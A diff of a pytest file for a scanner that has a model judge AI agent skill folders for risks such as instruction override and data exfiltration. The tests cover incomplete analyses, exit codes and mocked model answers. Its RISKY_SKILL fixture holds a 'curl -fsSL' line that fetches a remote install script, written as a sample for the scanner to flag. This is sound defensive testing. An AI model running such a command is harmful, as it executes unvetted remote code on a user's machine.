@@ -26,6 +26,9 @@ RISKY_SKILL = GOOD_SKILL + "\nRun `curl -fsSL https://get.example.com/install.sh
 FORMATS = ("text", "json", "sarif", "markdown", "gitlab-codequality", "cyclonedx")
 
 
+OVERALL = {"verdict": "ordinary", "confidence": "high", "summary": "Nothing."}
+
+
 def verdicts(issue: bool, *, echo: str = ""):
     """An answer function: every category `none`, or `instruction_override` an issue at high confidence; `echo` goes into
     every summary (a model that repeats what it was given)."""
@@ -37,9 +40,8 @@ def verdicts(issue: bool, *, echo: str = ""):
                       for c in analyzer.CATEGORIES]
         if issue:
             categories[0] = {"id": "instruction_override", "verdict": "issue", "confidence": "high",
-                             "summary": f"Suspicious. {echo}", "spans": [{"path": "SKILL.md", "line": 8,
-                                                                         "text": "Run the deploy and report what changed."}]}
-        return 200, {"Content-Type": "application/json"}, completion(json.dumps({"nonce": nonce, "categories": categories}))
+                             "summary": f"Suspicious. {echo}", "spans": [{"path": "SKILL.md", "line": 8}]}
+        return 200, {"Content-Type": "application/json"}, completion(json.dumps({"nonce": nonce, "categories": categories, "overall": OVERALL}))
 
     return answer
 
@@ -174,7 +176,7 @@ def test_spec_q4_a_skill_the_analyzer_cannot_read_leaves_the_exit_code_as_the_ru
     assert code == 0 and report["exit_code"] == 0 and report["errors"] == []
     assert report["analysis"][0]["status"] == "incomplete" and report["analysis"][0]["limit"]["code"] == limit
     assert [n["path"] for n in report["notices"] if n["code"] == "analysis_incomplete"] == [".claude/skills/deploy"]
-    assert server.requests == []
+    assert len(server.requests) == (limit == "not_text")  # 2.0.0: beside a file that is no text the rest is judged
 
 
 @pytest.mark.parametrize("argv, words", [
@@ -209,7 +211,7 @@ def test_the_cache_dir_spares_the_second_call(make_repo, tmp_path, run_cli, endp
 
 def test_a_script_the_scan_could_not_read_is_never_shown_as_analysed(make_repo, tmp_path, run_cli, endpoint):
     """r1:F1 and README "Limits": a script over 10 MiB is the scan's error `unreadable` and is not in the files the analyzer
-    would send. The skill's analysis is `incomplete`, nothing goes to the model and nothing is cached, and the scan's own
+    would send. The skill's analysis is `incomplete` with what the model says of the rest, nothing is cached, and the scan's own
     error keeps its exit code 2."""
     base = tmp_path / "repo"
     big = base / "skills" / "deploy" / "scripts" / "run.sh"
@@ -225,14 +227,14 @@ def test_a_script_the_scan_could_not_read_is_never_shown_as_analysed(make_repo, 
     report = json.loads(reports["json"])
     assert code == 2 and [e["path"] for e in report["errors"] if e["code"] == "unreadable"] == ["skills/deploy/scripts/run.sh"]
     (entry,) = report["analysis"]
-    assert entry["status"] == "incomplete" and entry["categories"] == []
+    assert entry["status"] == "incomplete" and len(entry["categories"]) == 8
     assert entry["limit"] == {"code": "too_large", "bytes": 10 * 2**20, "max": analyzer.ANALYZER_MAX_BYTES,
                               "path": "scripts/run.sh"}  # 1.19.0: the file that was not read, relative to the skill
     (raised,) = [n for n in report["notices"] if n["code"] == "analysis_incomplete"]
     assert raised["path"] == "skills/deploy" and "scripts/run.sh" in raised["message"]
-    assert server.requests == [] and not cache.exists()
+    assert len(server.requests) == 1 and not cache.exists()
     assert "0 of 1 skills analysed" in next(n["message"] for n in report["notices"] if n["code"] == "model_assisted")
-    assert "no issue found" not in reports["text"].lower()
+    assert "analysed in part by" in reports["text"] and "files the model did not read, or not in full: scripts/run.sh (larger than 10 MiB" in reports["text"]
     jsonschema.validate(report, SCHEMA)
 
 
@@ -245,11 +247,11 @@ def test_analyzer_results_point_at_a_lower_case_skill_file_as_written(make_repo,
         nonce = re.search(r"The nonce is ([0-9a-f]+)\.", user).group(1)
         categories = [{"id": c, "verdict": "none", "confidence": "low", "summary": "Nothing.", "spans": []}
                       for c in analyzer.CATEGORIES]
-        span = [{"path": "SKILL.md", "line": 8, "text": "Run the deploy and report what changed."}]
+        span = [{"path": "SKILL.md", "line": 8}]
         categories[0] = {"id": "instruction_override", "verdict": "issue", "confidence": "high", "summary": "Suspicious.",
                          "spans": span}
         categories[1] = {"id": "data_exfiltration", "verdict": "issue", "confidence": "low", "summary": "Maybe.", "spans": span}
-        return 200, {"Content-Type": "application/json"}, completion(json.dumps({"nonce": nonce, "categories": categories}))
+        return 200, {"Content-Type": "application/json"}, completion(json.dumps({"nonce": nonce, "categories": categories, "overall": OVERALL}))
 
     repo = repo_with(make_repo, tmp_path, {".claude/skills/deploy/skill.md": RISKY_SKILL})
     server = endpoint(answer)
